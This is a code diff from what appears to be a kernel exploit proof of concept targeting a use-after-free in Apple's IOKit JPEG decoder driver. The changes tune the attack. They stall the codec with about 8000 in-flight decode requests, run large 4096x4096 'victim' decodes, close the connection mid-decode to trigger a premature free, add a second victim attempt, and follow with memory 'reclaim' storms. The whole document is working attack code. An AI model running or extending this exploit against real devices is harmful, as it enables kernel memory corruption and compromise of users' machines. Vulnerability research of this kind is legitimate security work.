@@ -1686,8 +1686,8 @@ static void jpeg_uaf_probe(void)
     IOServiceClose(probe0);
     usleep(300000);
 
-    // mass stall: 8x60 conns x 8 reqs (~3840 in-flight decodes)
-    const int STHREADS = 8, SITERS = 60, SREQS = 8;
+    // mass stall: 8x100 conns x 10 reqs = ~8000 in-flight, codec spread 0-3
+    const int STHREADS = 8, SITERS = 100, SREQS = 10;
     __block int32_t sConn = 0, sReq = 0, sFail = 0;
     printf("[i] 20687: mass stall start %dx%dx%d\n", STHREADS, SITERS, SREQS);
     dispatch_group_t sgroup = dispatch_group_create();
@@ -1699,7 +1699,7 @@ static void jpeg_uaf_probe(void)
                     __sync_fetch_and_add(&sFail, 1); continue;
                 }
                 int cnt = jpeg_submit(mc, srcID, dstID, W, H, SREQS,
-                                      0x31310000 + (t << 8) + i, 0, 0);
+                                      0x31310000 + (t << 8) + i, 0, (i + t) & 3);
                 if (cnt < SREQS) __sync_fetch_and_add(&sFail, 1);
                 IOServiceClose(mc);
                 __sync_fetch_and_add(&sReq, cnt);
@@ -1707,7 +1707,7 @@ static void jpeg_uaf_probe(void)
             }
         });
     }
-    dispatch_group_wait(sgroup, dispatch_time(DISPATCH_TIME_NOW, 120 * NSEC_PER_SEC));
+    dispatch_group_wait(sgroup, dispatch_time(DISPATCH_TIME_NOW, 180 * NSEC_PER_SEC));
     printf("[i] 20687: mass stall done conn=%d req=%d fail=%d\n", sConn, sReq, sFail);
     usleep(1000000);
 
@@ -1732,7 +1732,16 @@ static void jpeg_uaf_probe(void)
     printf("[i] 20687: early reclaim done conns=%d\n", g_jpeg_reclaim_count);
     usleep(100000);
 
-    // victim: sync decode in flight + close -> terminatePhase1 -> timeout free
+    // victim: BIG sync decode (4096x4096 = slower, more likely >10s wait)
+    // + close while in flight -> terminatePhase1 -> timeout free skips dequeue
+    NSData *bigJPEG = jpeg_make_data(4096, 4096);
+    IOSurfaceRef bigSrc = jpeg_src_surface(bigJPEG);
+    IOSurfaceRef bigDst = jpeg_dst_surface(4096, 4096);
+    uint32_t bSrcID = bigSrc ? IOSurfaceGetID(bigSrc) : srcID;
+    uint32_t bDstID = bigDst ? IOSurfaceGetID(bigDst) : dstID;
+    printf("[i] 20687: big surfaces src=%u dst=%u jpeg=%lu\n", bSrcID, bDstID,
+           (unsigned long)bigJPEG.length);
+
     io_connect_t victim = 0;
     kern_return_t vor = IOServiceOpen(svc, mach_task_self(), 0, &victim);
     printf("[i] 20687: victim open kr=%#x conn=%#x\n", vor, victim);
@@ -1742,7 +1751,7 @@ static void jpeg_uaf_probe(void)
         dispatch_group_t vg = dispatch_group_create();
         dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
             AJPEGStruct input, output = {0};
-            jpeg_fill(&input, srcID, dstID, W, H, 0, 0, 0);
+            jpeg_fill(&input, bSrcID, bDstID, 4096, 4096, 0, 0, 0);
             size_t outSize = sizeof(output);
             CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
             syncKr = IOConnectCallStructMethod(victim, 1, &input, sizeof(input),
@@ -1750,17 +1759,49 @@ static void jpeg_uaf_probe(void)
             syncDt = CFAbsoluteTimeGetCurrent() - t0;
             printf("[i] 20687: victim sync kr=%#x dt=%.3fs\n", syncKr, syncDt);
         });
-        usleep(100000);
+        usleep(200000);
         dispatch_group_async(vg, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
             printf("[i] 20687: closing victim during sync\n");
             kern_return_t cr = IOServiceClose(victim);
             printf("[i] 20687: victim close kr=%#x\n", cr);
         });
-        dispatch_group_wait(vg, dispatch_time(DISPATCH_TIME_NOW, 20 * NSEC_PER_SEC));
+        dispatch_group_wait(vg, dispatch_time(DISPATCH_TIME_NOW, 25 * NSEC_PER_SEC));
         printf("[i] 20687: close-during-sync done kr=%#x dt=%.3fs\n", syncKr, syncDt);
     }
+    if (bigSrc) CFRelease(bigSrc);
+    if (bigDst) CFRelease(bigDst);
 
-    // post-victim reclaim storm
+    // second victim attempt (codec still saturated)
+    io_connect_t victim2 = 0;
+    if (IOServiceOpen(svc, mach_task_self(), 0, &victim2) == KERN_SUCCESS && victim2) {
+        __block kern_return_t sk2 = 0xdead;
+        __block CFTimeInterval sd2 = 0;
+        dispatch_group_t vg2 = dispatch_group_create();
+        NSData *bj2 = jpeg_make_data(4096, 4096);
+        IOSurfaceRef bs2 = jpeg_src_surface(bj2);
+        IOSurfaceRef bd2 = jpeg_dst_surface(4096, 4096);
+        uint32_t s2 = bs2 ? IOSurfaceGetID(bs2) : srcID;
+        uint32_t d2 = bd2 ? IOSurfaceGetID(bd2) : dstID;
+        dispatch_group_async(vg2, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            AJPEGStruct input, output = {0};
+            jpeg_fill(&input, s2, d2, 4096, 4096, 0, 0, 1);
+            size_t outSize = sizeof(output);
+            CFTimeInterval t0 = CFAbsoluteTimeGetCurrent();
+            sk2 = IOConnectCallStructMethod(victim2, 1, &input, sizeof(input),
+                                            &output, &outSize);
+            sd2 = CFAbsoluteTimeGetCurrent() - t0;
+            printf("[i] 20687: victim2 sync kr=%#x dt=%.3fs\n", sk2, sd2);
+        });
+        usleep(300000);
+        dispatch_group_async(vg2, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            printf("[i] 20687: closing victim2 during sync\n");
+            IOServiceClose(victim2);
+        });
+        dispatch_group_wait(vg2, dispatch_time(DISPATCH_TIME_NOW, 25 * NSEC_PER_SEC));
+        printf("[i] 20687: victim2 done kr=%#x dt=%.3fs\n", sk2, sd2);
+        if (bs2) CFRelease(bs2);
+        if (bd2) CFRelease(bd2);
+    }
     const int RTHREADS = 8, RREQS = 5;
     printf("[i] 20687: reclaim storm2 start\n");
     dispatch_group_t rg = dispatch_group_create();
